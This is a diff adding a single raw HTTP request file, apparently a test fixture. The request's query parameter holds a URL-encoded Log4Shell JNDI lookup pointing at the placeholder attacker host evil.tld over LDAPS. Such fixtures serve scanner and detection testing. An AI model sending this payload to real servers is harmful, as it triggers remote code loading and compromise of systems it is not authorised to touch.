@@ -1,0 +1,4 @@
+GET /a?id=%24%7Bjndi%3Aldaps%3A%2F%2Fevil.tld%3A636%2Fa%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
